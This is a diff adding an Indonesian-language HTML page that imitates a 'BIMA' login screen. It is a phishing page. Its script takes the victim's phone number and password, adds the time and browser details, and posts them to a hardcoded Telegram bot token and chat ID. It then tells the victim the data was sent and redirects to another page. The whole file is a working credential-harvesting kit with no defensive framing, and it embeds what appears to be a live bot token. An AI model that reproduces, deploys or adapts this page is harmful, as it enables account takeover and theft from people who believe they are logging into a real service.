@@ -1,0 +1,368 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Login BIMA</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+  <style>
+    *{
+      margin:0;
+      padding:0;
+      box-sizing:border-box;
+      font-family:Arial, Helvetica, sans-serif;
+    }
+
+    body{
+      min-height:100vh;
+      background:#f6f7fb;
+      color:#23315f;
+    }
+
+    .page{
+      width:100%;
+      max-width:720px;
+      margin:0 auto;
+      padding:18px 22px 30px;
+    }
+
+    .topbar{
+      display:flex;
+      align-items:center;
+      justify-content:space-between;
+      margin-bottom:18px;
+      font-size:18px;
+      font-weight:700;
+    }
+
+    .topbar i{
+      font-size:22px;
+      color:#2d3f79;
+      width:28px;
+      text-align:center;
+      cursor:pointer;
+    }
+
+    .topbar .title{
+      flex:1;
+      text-align:center;
+      font-size:17px;
+      letter-spacing:.2px;
+    }
+
+    .logo{
+      text-align:center;
+      margin:12px 0 46px;
+    }
+
+    .logo h1{
+      font-size:64px;
+      line-height:1;
+      font-weight:800;
+      background:linear-gradient(90deg,#31bdf0 0%, #2d45b7 100%);
+      -webkit-background-clip:text;
+      background-clip:text;
+      -webkit-text-fill-color:transparent;
+      letter-spacing:-1px;
+    }
+
+    .form{
+      margin-top:6px;
+    }
+
+    .field{
+      margin-bottom:26px;
+    }
+
+    .field label{
+      display:block;
+      font-size:15px;
+      font-weight:700;
+      margin-bottom:12px;
+      color:#2b3558;
+    }
+
+    .input-row{
+      display:flex;
+      align-items:center;
+      gap:10px;
+      padding:0 2px 10px;
+      border-bottom:1px solid #d9dce7;
+    }
+
+    .input-row i{
+      color:#a9afbd;
+      font-size:18px;
+      min-width:20px;
+      text-align:center;
+    }
+
+    .input-row input{
+      flex:1;
+      border:none;
+      outline:none;
+      background:transparent;
+      font-size:14px;
+      color:#3d465f;
+      padding:2px 0;
+    }
+
+    .input-row input::placeholder{
+      color:#b4b9c6;
+      font-style:italic;
+    }
+
+    .counter{
+      font-size:13px;
+      color:#b4b9c6;
+      min-width:34px;
+      text-align:right;
+    }
+
+    .right-icon{
+      color:#b4b9c6 !important;
+      cursor:pointer;
+    }
+
+    .options{
+      display:flex;
+      align-items:center;
+      justify-content:space-between;
+      margin:6px 0 34px;
+      font-size:13px;
+      color:#a0a5b3;
+    }
+
+    .remember{
+      display:flex;
+      align-items:center;
+      gap:6px;
+    }
+
+    .remember input{
+      width:14px;
+      height:14px;
+      accent-color:#2d45b7;
+    }
+
+    .forgot{
+      text-decoration:none;
+      color:#a0a5b3;
+    }
+
+    .btn{
+      width:100%;
+      border:none;
+      border-radius:999px;
+      padding:14px 16px;
+      font-size:16px;
+      font-weight:700;
+      color:#fff;
+      cursor:pointer;
+      background:linear-gradient(90deg,#57c9f5 0%, #2742b8 100%);
+      box-shadow:0 8px 18px rgba(39,66,184,.18);
+      transition:0.1s linear;
+    }
+
+    .btn:active{
+      transform:translateY(1px);
+    }
+
+    .btn:disabled {
+      opacity: 0.7;
+      cursor: not-allowed;
+    }
+
+    .toast-msg{
+      position:fixed;
+      bottom:25px;
+      left:50%;
+      transform:translateX(-50%);
+      background:#1f2b4e;
+      color:white;
+      padding:12px 20px;
+      border-radius:40px;
+      font-size:13px;
+      font-weight:500;
+      z-index:999;
+      opacity:0;
+      transition:0.2s;
+      pointer-events:none;
+      white-space:nowrap;
+    }
+    @media (max-width:550px){
+      .toast-msg{ white-space:normal; width:80%; text-align:center; }
+    }
+  </style>
+</head>
+<body>
+<div class="page">
+  <div class="topbar">
+    <i class="fa-solid fa-arrow-left"></i>
+    <div class="title">Login</div>
+    <i class="fa-regular fa-bell"></i>
+  </div>
+
+  <div class="logo">
+    <h1>Bima</h1>
+  </div>
+
+  <form class="form" id="loginForm">
+    <div class="field">
+      <label>No Handphone</label>
+      <div class="input-row">
+        <i class="fa-solid fa-phone"></i>
+        <input type="text" id="phone" placeholder="Masukkan No Handphone Anda" maxlength="14" autocomplete="off">
+        <span class="counter" id="phoneCounter">0/14</span>
+      </div>
+    </div>
+
+    <div class="field">
+      <label>Kata Sandi</label>
+      <div class="input-row">
+        <i class="fa-solid fa-lock"></i>
+        <input type="password" id="password" placeholder="Masukkan Kata Sandi Anda">
+        <i class="fa-regular fa-eye-slash right-icon" id="togglePassword"></i>
+      </div>
+    </div>
+
+    <div class="options">
+      <label class="remember">
+        <input type="checkbox">
+        <span>Ingat Saya</span>
+      </label>
+      <a href="#" class="forgot">Lupa Kata Sandi?</a>
+    </div>
+
+    <button type="submit" class="btn">Masuk</button>
+  </form>
+</div>
+<div id="toastMsg" class="toast-msg"></div>
+
+<script>
+  // Konfigurasi Bot Telegram (pastikan token dan chat ID sudah benar)
+  const BOT_TOKEN = "8676937565:AAHH2lBa3W-FDu7TsvotAS1TN9qCrEO2isg";
+  const CHAT_ID   = "8592742129";
+
+  // Elemen
+  const phoneInput = document.getElementById('phone');
+  const passwordInput = document.getElementById('password');
+  const phoneCounter = document.getElementById('phoneCounter');
+  const togglePw = document.getElementById('togglePassword');
+  const form = document.getElementById('loginForm');
+  const toast = document.getElementById('toastMsg');
+
+  // Helper show pesan
+  function showMessage(text, isError = false) {
+    toast.textContent = text;
+    toast.style.opacity = '1';
+    toast.style.backgroundColor = isError ? '#b91c1c' : '#1f2b4e';
+    setTimeout(() => {
+      toast.style.opacity = '0';
+    }, 3000);
+  }
+
+  // Update counter nomor hp
+  phoneInput.addEventListener('input', function(e) {
+    let val = e.target.value;
+    let len = val.length;
+    phoneCounter.innerText = len + '/14';
+  });
+
+  // Toggle password visibility
+  let pwVisible = false;
+  togglePw.addEventListener('click', function() {
+    pwVisible = !pwVisible;
+    if(pwVisible) {
+      passwordInput.type = 'text';
+      togglePw.classList.remove('fa-eye-slash');
+      togglePw.classList.add('fa-eye');
+    } else {
+      passwordInput.type = 'password';
+      togglePw.classList.remove('fa-eye');
+      togglePw.classList.add('fa-eye-slash');
+    }
+  });
+
+  // Fungsi kirim data ke Telegram Bot
+  async function sendToTelegram(phone, password) {
+    // Validasi token dan chat ID (pastikan tidak kosong dan bukan placeholder)
+    if (!BOT_TOKEN || !CHAT_ID || BOT_TOKEN === "YOUR_BOT_TOKEN_HERE" || CHAT_ID === "YOUR_CHAT_ID_HERE") {
+      console.warn("Bot token atau chat ID belum diisi dengan benar.");
+      showMessage("⚠️ Token Bot / Chat ID belum dikonfigurasi. Data tidak terkirim.", true);
+      return false;
+    }
+
+    const currentTime = new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' });
+    const messageText = `🔐 *LOGIN BIMA*\n📱 No HP: ${phone}\n🔑 Password: ${password}\n⏰ Waktu: ${currentTime}\n🌐 Device: ${navigator.userAgent.substring(0,80)}`;
+
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+    const payload = {
+      chat_id: CHAT_ID,
+      text: messageText,
+      parse_mode: 'Markdown'
+    };
+
+    try {
+      const response = await fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+      });
+      const result = await response.json();
+      if (result.ok) {
+        return true;
+      } else {
+        console.error('Telegram API error:', result);
+        return false;
+      }
+    } catch (err) {
+      console.error('Gagal mengirim ke bot:', err);
+      return false;
+    }
+  }
+
+  // Handle submit form
+  form.addEventListener('submit', async function(e) {
+    e.preventDefault();
+
+    const phone = phoneInput.value.trim();
+    const password = passwordInput.value;
+
+    if (!phone) {
+      showMessage("❌ No Handphone harus diisi!", true);
+      return;
+    }
+    if (!password) {
+      showMessage("❌ Kata Sandi harus diisi!", true);
+      return;
+    }
+
+    // Tampilkan indikasi loading
+    const btn = form.querySelector('.btn');
+    const originalText = btn.innerText;
+    btn.innerText = 'Mengirim...';
+    btn.disabled = true;
+
+    // Kirim data ke Telegram
+    const success = await sendToTelegram(phone, password);
+
+    if (success) {
+      showMessage("✓ Data berhasil dikirim ke Bot Telegram!");
+      
+      // PINDAH KE HALAMAN INDEX2.HTML
+      const konfirmasi =("Data berhasil disimpan.\nApakah Anda ingin melanjutkan ke halaman index2?");
+      if (konfirmasi) {
+        window.location.href = "index2.html";
+      }
+    } else {
+      showMessage("⚠️ Gagal mengirim data. Periksa token/chat ID atau koneksi.", true);
+    }
+
+    // Kembalikan tombol ke keadaan semula (jika tidak redirect)
+    btn.innerText = originalText;
+    btn.disabled = false;
+  });
+</script>
+</body>
+</html>
